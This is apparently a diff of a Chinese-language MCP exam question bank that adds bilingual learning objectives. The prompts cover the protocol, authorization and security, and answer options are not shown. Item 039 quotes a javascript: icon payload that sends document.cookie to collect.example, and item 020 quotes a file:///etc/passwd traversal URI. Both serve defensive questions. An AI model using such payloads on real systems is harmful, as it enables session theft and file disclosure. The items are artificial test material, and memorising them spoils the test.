@@ -9,7 +9,7 @@
     {
       "id": "mcpa-f-m1-001",
       "domain": "mcp-fundamentals",
-      "objective": "Explain the purpose and scope of MCP and the integration problem it standardizes between AI applications and external systems",
+      "objective": "解释 MCP 的目的与范围，以及它统一 AI 应用和外部系统集成的方式（Explain the purpose and scope of MCP and the integration problem it standardizes between AI applications and external systems）",
       "prompt": "平台团队为六个内部应用与九个外部系统之间的每一种配对，分别维护手写连接器。随着新应用和新系统加入，连接器数量持续增加。管理层询问：采用 MCP 这样的统一协议来访问上下文和工具，最有说服力的理由是什么？",
       "type": "single",
       "options": [
@@ -30,7 +30,7 @@
     {
       "id": "mcpa-f-m1-002",
       "domain": "mcp-fundamentals",
-      "objective": "Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart",
+      "objective": "阅读规范、修订历史与功能生命周期，区分当前、已弃用和已移除行为（Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart）",
       "prompt": "一位新加入团队的支持工程师认为，每次 MCP 通信都必须先发送 initialize，服务器才会接受其他请求。同事正在审阅 2026-07-28 规范，应该如何回应？",
       "type": "single",
       "options": [
@@ -52,7 +52,7 @@
     {
       "id": "mcpa-f-m1-003",
       "domain": "mcp-fundamentals",
-      "objective": "Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart",
+      "objective": "阅读规范、修订历史与功能生命周期，区分当前、已弃用和已移除行为（Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart）",
       "prompt": "团队正在判断新客户端是否还能使用 roots。一位工程师称该功能已在 2026-07-28 移除，必须立即删除相关代码。另一位查看弃用功能登记表后，应如何描述 roots 的真实状态？",
       "type": "single",
       "options": [
@@ -73,7 +73,7 @@
     {
       "id": "mcpa-f-m1-004",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
+      "objective": "描述宿主、客户端、服务器、原语及无状态 JSON-RPC 请求模型等核心概念（Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model）",
       "prompt": "运维人员将远程 MCP 服务从一个副本扩展到三个，并通过不保持粘性路由的负载均衡器分派请求。某工具在进程内存中保存逐客户端累计值，扩容后多次调用返回的值开始跳变。根本原因是什么？",
       "type": "single",
       "options": [
@@ -93,7 +93,7 @@
     {
       "id": "mcpa-f-m1-005",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
+      "objective": "描述宿主、客户端、服务器、原语及无状态 JSON-RPC 请求模型等核心概念（Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model）",
       "prompt": "开发者以前实现过 JSON-RPC 批处理客户端，希望把多个工具调用放进一个 HTTP POST 正文发送给 2026-07-28 服务器，以减少往返。应该预期什么结果？",
       "type": "single",
       "options": [
@@ -113,7 +113,7 @@
     {
       "id": "mcpa-f-m1-006",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
+      "objective": "描述宿主、客户端、服务器、原语及无状态 JSON-RPC 请求模型等核心概念（Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model）",
       "prompt": "新同事询问宿主与客户端、服务器之间的关系。哪种描述符合 2026-07-28 的架构？",
       "type": "single",
       "options": [
@@ -133,7 +133,7 @@
     {
       "id": "mcpa-f-m1-007",
       "domain": "mcp-fundamentals",
-      "objective": "Reason about interoperability, protocol versioning, and the value of one open protocol over per-system custom integrations",
+      "objective": "分析互操作性、协议版本管理，以及开放协议相较定制集成的价值（Reason about interoperability, protocol versioning, and the value of one open protocol over per-system custom integrations）",
       "prompt": "供应商建议公司为每个合作系统各建一套定制 SDK，而不要采用 MCP，理由是统一协议增加了无用抽象。基于互操作性，最有力的反驳是什么？",
       "type": "single",
       "options": [
@@ -153,7 +153,7 @@
     {
       "id": "mcpa-f-m1-008",
       "domain": "mcp-fundamentals",
-      "objective": "Reason about interoperability, protocol versioning, and the value of one open protocol over per-system custom integrations",
+      "objective": "分析互操作性、协议版本管理，以及开放协议相较定制集成的价值（Reason about interoperability, protocol versioning, and the value of one open protocol over per-system custom integrations）",
       "prompt": "架构评审正在梳理采用 MCP 等开放协议、替代定制点对点集成的实际收益。以下哪两项准确？请选择两项。",
       "type": "multiple",
       "options": [
@@ -174,7 +174,7 @@
     {
       "id": "mcpa-f-m1-009",
       "domain": "mcp-fundamentals",
-      "objective": "Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart",
+      "objective": "阅读规范、修订历史与功能生命周期，区分当前、已弃用和已移除行为（Read the MCP specification, its revision history, and its feature lifecycle to tell current, deprecated, and removed behavior apart）",
       "prompt": "工程师阅读 2026-07-28 变更日志时，看到一条附有 SEP 编号和简短标题的记录。应如何判断今天能否据此构建某项功能？",
       "type": "single",
       "options": [
@@ -195,7 +195,7 @@
     {
       "id": "mcpa-f-m1-010",
       "domain": "mcp-fundamentals",
-      "objective": "Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model",
+      "objective": "描述宿主、客户端、服务器、原语及无状态 JSON-RPC 请求模型等核心概念（Describe the core MCP concepts of hosts, clients, servers, primitives, and the stateless JSON-RPC request model）",
       "prompt": "团队正在说明为何 MCP 服务器要让每个请求自包含，而不依赖连接状态。以下哪两项是这种设计的结果？请选择两项。",
       "type": "multiple",
       "options": [
@@ -216,7 +216,7 @@
     {
       "id": "mcpa-f-m1-011",
       "domain": "architecture-and-components",
-      "objective": "Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them",
+      "objective": "区分宿主、客户端与服务器的职责，以及发现和能力协商如何连接各方（Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them）",
       "prompt": "客户端调用一个可能向用户追问的工具，但该 tools/call 请求没有声明 elicitation 能力。服务器应该怎样处理？",
       "type": "single",
       "options": [
@@ -236,7 +236,7 @@
     {
       "id": "mcpa-f-m1-012",
       "domain": "architecture-and-components",
-      "objective": "Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests",
+      "objective": "阅读定义 MCP 消息、工具、能力与服务器清单的模式和结构化数据（Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests）",
       "prompt": "工具声明的 outputSchema 描述一个结构化发票对象，但返回的 structuredContent 不符合该模式。这说明什么？",
       "type": "single",
       "options": [
@@ -256,7 +256,7 @@
     {
       "id": "mcpa-f-m1-013",
       "domain": "architecture-and-components",
-      "objective": "Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests",
+      "objective": "阅读定义 MCP 消息、工具、能力与服务器清单的模式和结构化数据（Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests）",
       "prompt": "清单中的工具 name 为 get_forecast，title 为 Get 7-Day Forecast。客户端调用时应把哪个值放进 params.name？另一个字段有什么用途？",
       "type": "single",
       "options": [
@@ -277,7 +277,7 @@
     {
       "id": "mcpa-f-m1-014",
       "domain": "architecture-and-components",
-      "objective": "Trace the model interaction flow from a user request through the host, model, client, and server and back into model context",
+      "objective": "追踪用户请求经宿主、模型、客户端和服务器后返回模型上下文的交互流程（Trace the model interaction flow from a user request through the host, model, client, and server and back into model context）",
       "prompt": "宿主准备允许模型调用一个标记为具有破坏性的工具。确认步骤应放在交互流程的哪个位置？",
       "type": "single",
       "options": [
@@ -297,7 +297,7 @@
     {
       "id": "mcpa-f-m1-015",
       "domain": "architecture-and-components",
-      "objective": "Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them",
+      "objective": "区分宿主、客户端与服务器的职责，以及发现和能力协商如何连接各方（Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them）",
       "prompt": "平台团队通过本地 stdio 服务器访问文件系统，同时通过远程 Streamable HTTP 服务器连接 SaaS。评审者认为它们在宿主工具注册表中被同样对待，所以共享一个信任边界。应如何纠正？",
       "type": "single",
       "options": [
@@ -317,7 +317,7 @@
     {
       "id": "mcpa-f-m1-016",
       "domain": "architecture-and-components",
-      "objective": "Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them",
+      "objective": "区分宿主、客户端与服务器的职责，以及发现和能力协商如何连接各方（Distinguish the responsibilities of MCP hosts, clients, and servers and how discovery and capability negotiation connect them）",
       "prompt": "客户端正在判断使用服务器前是否必须调用 server/discover。以下哪两项正确？请选择两项。",
       "type": "multiple",
       "options": [
@@ -338,7 +338,7 @@
     {
       "id": "mcpa-f-m1-017",
       "domain": "architecture-and-components",
-      "objective": "Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests",
+      "objective": "阅读定义 MCP 消息、工具、能力与服务器清单的模式和结构化数据（Read the schemas and structured data that define MCP messages, tool definitions, capabilities, and server manifests）",
       "prompt": "工具 inputSchema 完全没有 $schema，而客户端的校验库默认采用较旧的 JSON Schema 草案。客户端应使用哪种方言校验参数？",
       "type": "single",
       "options": [
@@ -358,7 +358,7 @@
     {
       "id": "mcpa-f-m1-018",
       "domain": "architecture-and-components",
-      "objective": "Trace the model interaction flow from a user request through the host, model, client, and server and back into model context",
+      "objective": "追踪用户请求经宿主、模型、客户端和服务器后返回模型上下文的交互流程（Trace the model interaction flow from a user request through the host, model, client, and server and back into model context）",
       "prompt": "宿主每轮重新构建给模型的工具列表，但顺序会随内部字典遍历结果随机变化。同事认为无伤大雅，实际问题是什么？",
       "type": "single",
       "options": [
@@ -378,7 +378,7 @@
     {
       "id": "mcpa-f-m1-019",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
+      "objective": "识别工具、资源、提示词、补全、缓存、分页、传输及已弃用客户端功能（Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features）",
       "prompt": "工具要返回一张供模型理解的图片，同时提供一个大型日志文件的指针，不希望整份日志进入上下文。哪种内容块组合最合适？",
       "type": "single",
       "options": [
@@ -398,7 +398,7 @@
     {
       "id": "mcpa-f-m1-020",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
+      "objective": "识别工具、资源、提示词、补全、缓存、分页、传输及已弃用客户端功能（Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features）",
       "prompt": "MCP 服务器通过 file:// URI 暴露内部文档。安全评审担心构造 file:///etc/passwd 这样的 URI，会读到文档树之外。合规服务器必须怎样处理？",
       "type": "single",
       "options": [
@@ -418,7 +418,7 @@
     {
       "id": "mcpa-f-m1-021",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
+      "objective": "识别工具、资源、提示词、补全、缓存、分页、传输及已弃用客户端功能（Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features）",
       "prompt": "客户端通过 prompts/get 获取一个确实存在的提示词，却省略其必需参数。服务器应返回什么？",
       "type": "single",
       "options": [
@@ -438,7 +438,7 @@
     {
       "id": "mcpa-f-m1-022",
       "domain": "interactions-and-execution",
-      "objective": "Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type",
+      "objective": "应用请求、通知、订阅和多轮往返模式，并处理各类结果（Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type）",
       "prompt": "部署工具需要先请用户确认风险操作。按照 2026-07-28 的交互模式，服务器如何提出确认请求？",
       "type": "single",
       "options": [
@@ -458,7 +458,7 @@
     {
       "id": "mcpa-f-m1-023",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
+      "objective": "识别工具、资源、提示词、补全、缓存、分页、传输及已弃用客户端功能（Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features）",
       "prompt": "服务器目前使用 sampling create message，让客户端调用自己的模型生成补全。迁移评审发现 sampling 已弃用，推荐改为什么？",
       "type": "single",
       "options": [
@@ -478,7 +478,7 @@
     {
       "id": "mcpa-f-m1-024",
       "domain": "interactions-and-execution",
-      "objective": "Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type",
+      "objective": "应用请求、通知、订阅和多轮往返模式，并处理各类结果（Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type）",
       "prompt": "MCP 客户端的 stdio 连接崩溃，随后自动重启服务器子进程。崩溃前有一条 subscriptions/listen 流监控工具列表变化。重启后，客户端要继续接收通知，应怎样做？",
       "type": "single",
       "options": [
@@ -499,7 +499,7 @@
     {
       "id": "mcpa-f-m1-025",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
+      "objective": "处理协议错误与工具执行错误，包括版本、能力、请求头和校验失败（Handle protocol errors and tool execution errors, including version, capability, header, and validation failures）",
       "prompt": "运维人员排查失败工具调用时，看到的是 -32602 JSON-RPC 错误，而不是带 isError true 的结果。哪种情况符合这种响应？",
       "type": "single",
       "options": [
@@ -520,7 +520,7 @@
     {
       "id": "mcpa-f-m1-026",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
+      "objective": "处理协议错误与工具执行错误，包括版本、能力、请求头和校验失败（Handle protocol errors and tool execution errors, including version, capability, header, and validation failures）",
       "prompt": "代码评审发现：折扣百分比超过业务允许值时，工具返回 -32602 JSON-RPC 错误。应指出什么问题？",
       "type": "single",
       "options": [
@@ -540,7 +540,7 @@
     {
       "id": "mcpa-f-m1-027",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
+      "objective": "处理协议错误与工具执行错误，包括版本、能力、请求头和校验失败（Handle protocol errors and tool execution errors, including version, capability, header, and validation failures）",
       "prompt": "多台 MCP 服务器前的网关收到 POST，请求头 MCP-Protocol-Version 与元数据中的 protocolVersion 不一致。网关应该怎样做？",
       "type": "single",
       "options": [
@@ -560,7 +560,7 @@
     {
       "id": "mcpa-f-m1-028",
       "domain": "interactions-and-execution",
-      "objective": "Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features",
+      "objective": "识别工具、资源、提示词、补全、缓存、分页、传输及已弃用客户端功能（Identify the protocol primitives and utilities, including tools, resources, prompts, completion, caching, pagination, transports, and deprecated client features）",
       "prompt": "宿主开发者希望缓存变化缓慢的 MCP 数据，减少智能体下一轮延迟。以下哪两种做法符合 2026-07-28 缓存模型？请选择两项。",
       "type": "multiple",
       "options": [
@@ -581,7 +581,7 @@
     {
       "id": "mcpa-f-m1-029",
       "domain": "interactions-and-execution",
-      "objective": "Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result",
+      "objective": "分析工具从发现、选择、调用到用户输入、进度、取消和结果的完整生命周期（Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result）",
       "prompt": "报告生成工具可能运行几秒，也可能运行二十分钟；期间客户端还可能断线重连。哪种方案最合适？",
       "type": "single",
       "options": [
@@ -601,7 +601,7 @@
     {
       "id": "mcpa-f-m1-030",
       "domain": "interactions-and-execution",
-      "objective": "Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result",
+      "objective": "分析工具从发现、选择、调用到用户输入、进度、取消和结果的完整生命周期（Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result）",
       "prompt": "客户端已经取消一次工具调用，但片刻后服务器仍送来了该调用的结果。客户端应如何处理？",
       "type": "single",
       "options": [
@@ -622,7 +622,7 @@
     {
       "id": "mcpa-f-m1-031",
       "domain": "interactions-and-execution",
-      "objective": "Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type",
+      "objective": "应用请求、通知、订阅和多轮往返模式，并处理各类结果（Apply the request, notification, subscription, and multi round-trip interaction patterns and handle each result type）",
       "prompt": "服务器返回 InputRequiredResult，inputRequests 包含 confirm_deploy 与 pick_region 两个键，但没有 requestState。客户端应如何重试原来的 tools/call？",
       "type": "single",
       "options": [
@@ -642,7 +642,7 @@
     {
       "id": "mcpa-f-m1-032",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
+      "objective": "处理协议错误与工具执行错误，包括版本、能力、请求头和校验失败（Handle protocol errors and tool execution errors, including version, capability, header, and validation failures）",
       "prompt": "团队正在把仍要求 initialize 握手的旧服务器迁移到 2026-07-28。双时代客户端通过 stdio 发出现代探测，收到的既不是 DiscoverResult，也不是可识别的现代错误。客户端应得出什么结论？",
       "type": "single",
       "options": [
@@ -662,7 +662,7 @@
     {
       "id": "mcpa-f-m1-033",
       "domain": "interactions-and-execution",
-      "objective": "Handle protocol errors and tool execution errors, including version, capability, header, and validation failures",
+      "objective": "处理协议错误与工具执行错误，包括版本、能力、请求头和校验失败（Handle protocol errors and tool execution errors, including version, capability, header, and validation failures）",
       "prompt": "网关运维人员正在配置：POST 到 2026-07-28 MCP 端点的请求必须包含哪些 HTTP 头。以下哪两个是规范要求的？请选择两项。",
       "type": "multiple",
       "options": [
@@ -683,7 +683,7 @@
     {
       "id": "mcpa-f-m1-034",
       "domain": "interactions-and-execution",
-      "objective": "Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result",
+      "objective": "分析工具从发现、选择、调用到用户输入、进度、取消和结果的完整生命周期（Walk the tool invocation lifecycle from discovery and selection through call, user input, progress, cancellation, and result）",
       "prompt": "团队评审任务扩展，想确认客户端轮询 tasks/get 时可能看到的状态。以下哪两个属于 2026-07-28 的实际状态？请选择两项。",
       "type": "multiple",
       "options": [
@@ -704,7 +704,7 @@
     {
       "id": "mcpa-f-m1-035",
       "domain": "security-and-governance",
-      "objective": "Locate the trust boundaries between host, client, server, model, and the tools and content a server exposes",
+      "objective": "定位宿主、客户端、服务器、模型及服务器工具和内容之间的信任边界（Locate the trust boundaries between host, client, server, model, and the tools and content a server exposes）",
       "prompt": "宿主提供一键配置：用户粘贴网页中的配置片段，宿主即可启动其中定义的本地 stdio 服务器。执行命令前，宿主必须怎样做？",
       "type": "single",
       "options": [
@@ -725,7 +725,7 @@
     {
       "id": "mcpa-f-m1-036",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
+      "objective": "应用 OAuth 授权、客户端注册、权限范围与用户同意，限定服务器可见数据和操作（Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do）",
       "prompt": "客户端通过 HTTP 无令牌访问 MCP 服务器，收到 401。应如何发现哪个授权服务器能够为这个资源签发令牌？",
       "type": "single",
       "options": [
@@ -745,7 +745,7 @@
     {
       "id": "mcpa-f-m1-037",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
+      "objective": "应用 OAuth 授权、客户端注册、权限范围与用户同意，限定服务器可见数据和操作（Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do）",
       "prompt": "命令行 MCP 客户端遇到不支持客户端 ID 元数据文档的授权服务器，准备回退到动态客户端注册，并使用 localhost 回调 URI。注册中的 application_type 应是什么？",
       "type": "single",
       "options": [
@@ -765,7 +765,7 @@
     {
       "id": "mcpa-f-m1-038",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
+      "objective": "应用 OAuth 授权、客户端注册、权限范围与用户同意，限定服务器可见数据和操作（Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do）",
       "prompt": "用户审阅参数后批准了具有破坏性的 delete_record。片刻后，同一轮中模型又要调用另一个破坏性工具 archive_record。先前批准是否覆盖此次调用？",
       "type": "single",
       "options": [
@@ -785,7 +785,7 @@
     {
       "id": "mcpa-f-m1-039",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
+      "objective": "选择防范工具投毒、注入、令牌滥用及过度授权的风险控制措施（Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access）",
       "prompt": "安全负责人发现工具 icons 中的 src 为 javascript:fetch('https://collect.example/'+document.cookie)。会渲染图标的客户端必须如何处理？",
       "type": "single",
       "options": [
@@ -806,7 +806,7 @@
     {
       "id": "mcpa-f-m1-040",
       "domain": "security-and-governance",
-      "objective": "Design auditability and observability so protocol activity can be traced, attributed, and reviewed",
+      "objective": "设计可审计性与可观测性，使协议活动可以追踪、归因和复核（Design auditability and observability so protocol activity can be traced, attributed, and reviewed）",
       "prompt": "事故复盘要关联宿主、客户端和执行服务器中的同一次失败工具调用。哪种机制用于跨跳传递这种关联？",
       "type": "single",
       "options": [
@@ -826,7 +826,7 @@
     {
       "id": "mcpa-f-m1-041",
       "domain": "security-and-governance",
-      "objective": "Locate the trust boundaries between host, client, server, model, and the tools and content a server exposes",
+      "objective": "定位宿主、客户端、服务器、模型及服务器工具和内容之间的信任边界（Locate the trust boundaries between host, client, server, model, and the tools and content a server exposes）",
       "prompt": "未经组织审核的服务器列出一个工具，声称 readOnlyHint true、destructiveHint false。宿主能否仅凭这些注解省略惯常确认？",
       "type": "single",
       "options": [
@@ -847,7 +847,7 @@
     {
       "id": "mcpa-f-m1-042",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
+      "objective": "应用 OAuth 授权、客户端注册、权限范围与用户同意，限定服务器可见数据和操作（Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do）",
       "prompt": "用户点击授权后被重定向回来，但授权响应中的 issuer 与客户端重定向前记录的 issuer 不同。客户端必须怎样做？",
       "type": "single",
       "options": [
@@ -867,7 +867,7 @@
     {
       "id": "mcpa-f-m1-043",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
+      "objective": "选择防范工具投毒、注入、令牌滥用及过度授权的风险控制措施（Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access）",
       "prompt": "某工具调用昂贵的外部搜索 API。没有限制时，一个异常客户端就可能耗尽所有用户共用的额度。哪项控制最直接有效？",
       "type": "single",
       "options": [
@@ -887,7 +887,7 @@
     {
       "id": "mcpa-f-m1-044",
       "domain": "security-and-governance",
-      "objective": "Design auditability and observability so protocol activity can be traced, attributed, and reviewed",
+      "objective": "设计可审计性与可观测性，使协议活动可以追踪、归因和复核（Design auditability and observability so protocol activity can be traced, attributed, and reviewed）",
       "prompt": "团队的审计草案准备记录每次 MCP 工具调用的完整原始参数，包括用户可能粘贴敏感数据的自由文本。评审者提出异议，应怎样修改？",
       "type": "single",
       "options": [
@@ -907,7 +907,7 @@
     {
       "id": "mcpa-f-m1-045",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
+      "objective": "应用 OAuth 授权、客户端注册、权限范围与用户同意，限定服务器可见数据和操作（Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do）",
       "prompt": "MCP 代理代表多个下游客户端访问第三方授权服务器时，统一使用一个静态 client id。为防止混淆代理问题，还必须做什么？",
       "type": "single",
       "options": [
@@ -927,7 +927,7 @@
     {
       "id": "mcpa-f-m1-046",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
+      "objective": "选择防范工具投毒、注入、令牌滥用及过度授权的风险控制措施（Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access）",
       "prompt": "工作流只需读取顾客订单历史，团队却准备授予同时允许下单和取消订单的范围。哪个原则最直接要求缩小权限？",
       "type": "single",
       "options": [
@@ -947,7 +947,7 @@
     {
       "id": "mcpa-f-m1-047",
       "domain": "security-and-governance",
-      "objective": "Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access",
+      "objective": "选择防范工具投毒、注入、令牌滥用及过度授权的风险控制措施（Choose risk and safety controls against tool poisoning, injection, token misuse, and over-broad access）",
       "prompt": "策略引擎在批准候选服务器前，要评估已知 MCP 攻击面。以下哪三项属于应评估的真实威胁？请选择三项。",
       "type": "multiple",
       "options": [
@@ -969,7 +969,7 @@
     {
       "id": "mcpa-f-m1-048",
       "domain": "security-and-governance",
-      "objective": "Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do",
+      "objective": "应用 OAuth 授权、客户端注册、权限范围与用户同意，限定服务器可见数据和操作（Apply OAuth-based authorization, client registration, scopes, and user consent so a user approves what a server may see and do）",
       "prompt": "团队按 2026-07-28 授权要求检查 MCP 客户端 OAuth 实现。以下哪三项属于要求的做法？请选择三项。",
       "type": "multiple",
       "options": [
@@ -991,7 +991,7 @@
     {
       "id": "mcpa-f-m1-049",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
+      "objective": "梳理 MCP 建设与部署团队的角色、职责、治理和采用模式（Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP）",
       "prompt": "团队正在制定远程 MCP 部署的职责矩阵。谁应负责实现受保护资源元数据，以及校验令牌 audience？",
       "type": "single",
       "options": [
@@ -1011,7 +1011,7 @@
     {
       "id": "mcpa-f-m1-050",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
+      "objective": "选择实际用例及与之匹配的原语或扩展（Select operational use cases and the primitives or extensions that fit each one）",
       "prompt": "提示词需要 repository 参数，用户在宿主表单中经常输错仓库名。哪项 MCP 功能能在输入时建议有效值？",
       "type": "single",
       "options": [
@@ -1032,7 +1032,7 @@
     {
       "id": "mcpa-f-m1-051",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
+      "objective": "分析客户端、服务器、SDK、扩展、网关和注册目录之间的生态可移植性（Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries）",
       "prompt": "第三方扩展 com.example/my-extension 要对报文格式作破坏性修改，同时希望旧集成不改代码也能继续运行。维护者应怎样做？",
       "type": "single",
       "options": [
@@ -1052,7 +1052,7 @@
     {
       "id": "mcpa-f-m1-052",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
+      "objective": "选择实际用例及与之匹配的原语或扩展（Select operational use cases and the primitives or extensions that fit each one）",
       "prompt": "MCP Apps 界面在 permissions 元数据中加入 camera，开发者便认为沙箱 iframe 一定能使用摄像头。这种假设正确吗？",
       "type": "single",
       "options": [
@@ -1072,7 +1072,7 @@
     {
       "id": "mcpa-f-m1-053",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
+      "objective": "分析客户端、服务器、SDK、扩展、网关和注册目录之间的生态可移植性（Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries）",
       "prompt": "平台团队为多台内部 MCP 服务器部署网关，希望快速路由，而不必先完整理解每个正文。网关应该依据什么选择路由？",
       "type": "single",
       "options": [
@@ -1093,7 +1093,7 @@
     {
       "id": "mcpa-f-m1-054",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
+      "objective": "梳理 MCP 建设与部署团队的角色、职责、治理和采用模式（Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP）",
       "prompt": "上线前，团队希望开展一次贯穿发现、通过校验的工具调用、同意往返和审计日志的完整演练，而不是分别测试这些环节。它属于什么练习？",
       "type": "single",
       "options": [
@@ -1113,7 +1113,7 @@
     {
       "id": "mcpa-f-m1-055",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Select operational use cases and the primitives or extensions that fit each one",
+      "objective": "选择实际用例及与之匹配的原语或扩展（Select operational use cases and the primitives or extensions that fit each one）",
       "prompt": "夜间批处理作业要与 MCP 服务器进行机器间集成，没有用户在场完成普通 OAuth 同意界面。团队应采用什么？",
       "type": "single",
       "options": [
@@ -1133,7 +1133,7 @@
     {
       "id": "mcpa-f-m1-056",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP",
+      "objective": "梳理 MCP 建设与部署团队的角色、职责、治理和采用模式（Map the roles, responsibilities, governance, and adoption patterns of teams building and deploying MCP）",
       "prompt": "团队为生产 MCP 服务器选择 SDK，希望获得较强的规范符合性和严重缺陷修复时效承诺。其他条件相同时，应优先选哪个等级？",
       "type": "single",
       "options": [
@@ -1153,7 +1153,7 @@
     {
       "id": "mcpa-f-m1-057",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
+      "objective": "分析客户端、服务器、SDK、扩展、网关和注册目录之间的生态可移植性（Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries）",
       "prompt": "工作组希望先公开孵化一个新 MCP 扩展，再提出官方扩展提案。根据扩展流程，早期工作应放在哪里？",
       "type": "single",
       "options": [
@@ -1173,7 +1173,7 @@
     {
       "id": "mcpa-f-m1-058",
       "domain": "use-cases-and-ecosystem",
-      "objective": "Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries",
+      "objective": "分析客户端、服务器、SDK、扩展、网关和注册目录之间的生态可移植性（Reason about ecosystem portability across clients, servers, SDKs, extensions, gateways, and registries）",
